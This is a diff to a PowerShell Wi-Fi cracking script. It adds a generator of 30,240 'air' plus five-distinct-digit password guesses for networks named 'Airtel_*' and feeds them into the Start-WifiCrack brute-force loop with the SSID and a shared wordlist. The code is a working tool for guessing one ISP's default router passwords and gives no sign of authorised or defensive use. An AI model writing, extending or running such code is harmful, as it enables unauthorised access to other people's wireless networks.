@@ -904,6 +904,33 @@ function Generate-PasswordList {
     return [System.Collections.Generic.List[string]]::new($uniquePasswords)
 }
 
+function Generate-AirtelPatternPasswords {
+    param([string]$SSID)
+
+    # If the network name starts with "Airtel_" (e.g. "Airtel_34F2"), generate
+    # passwords of the form air***** where each * is a DIFFERENT digit:
+    #   10P5 = 10*9*8*7*6 = 30,240 candidates (air01234, air01235, ... air98765)
+    if ($SSID -notmatch '(?i)^airtel_') { return @() }
+
+    $results = [System.Collections.Generic.List[string]]::new()
+    for ($a = 0; $a -le 9; $a++) {
+        for ($b = 0; $b -le 9; $b++) {
+            if ($b -eq $a) { continue }
+            for ($c = 0; $c -le 9; $c++) {
+                if ($c -eq $a -or $c -eq $b) { continue }
+                for ($d = 0; $d -le 9; $d++) {
+                    if ($d -eq $a -or $d -eq $b -or $d -eq $c) { continue }
+                    for ($e = 0; $e -le 9; $e++) {
+                        if ($e -eq $a -or $e -eq $b -or $e -eq $c -or $e -eq $d) { continue }
+                        [void]$results.Add("air$a$b$c$d$e")
+                    }
+                }
+            }
+        }
+    }
+    return $results
+}
+
 function Test-WifiConnection {
     param (
         [Parameter(Mandatory=$true)]
@@ -1252,7 +1279,10 @@ function Start-WifiCrack {
 
         # Build per-network candidate queues:
         # - the network name itself is checked exactly once per network
+        # - networks named "Airtel_*" also get the air***** pattern set (each * a
+        #   different digit -> 10P5 = 30,240 candidates), deduped against the rest
         # - then the shared non-name password list, minus that network's known-wrong passwords
+        $airtelPatternCache = @{}
         foreach ($ns in $networkStates) {
             $list = [System.Collections.Generic.List[string]]::new()
             $seen = [System.Collections.Generic.HashSet[string]]::new([StringComparer]::OrdinalIgnoreCase)
@@ -1261,6 +1291,20 @@ function Start-WifiCrack {
                 -not $ns.WrongPasswords.Contains($ssidAsPassword) -and $seen.Add($ssidAsPassword)) {
                 [void]$list.Add($ssidAsPassword)
             }
+
+            # Airtel_* pattern passwords (air***** with distinct digits)
+            if ($ssidAsPassword -match '(?i)^airtel_') {
+                if (-not $airtelPatternCache.ContainsKey('candidates')) {
+                    Write-Host "`nGenerating Airtel pattern passwords (air*****, distinct digits)..." -ForegroundColor Yellow
+                    $airtelPatternCache['candidates'] = Generate-AirtelPatternPasswords -SSID $ssidAsPassword
+                    Write-Host "Airtel pattern candidates generated: $($airtelPatternCache['candidates'].Count)" -ForegroundColor Cyan
+                    Write-Log "Generated $($airtelPatternCache['candidates'].Count) Airtel pattern passwords (air*****)" "INFO" $primaryPaths.LogFile $primaryPaths.DebugFile
+                }
+                foreach ($p in $airtelPatternCache['candidates']) {
+                    if (-not $ns.WrongPasswords.Contains($p) -and $seen.Add($p)) { [void]$list.Add($p) }
+                }
+            }
+
             foreach ($p in $passwords) {
                 if (-not $ns.WrongPasswords.Contains($p) -and $seen.Add($p)) { [void]$list.Add($p) }
             }
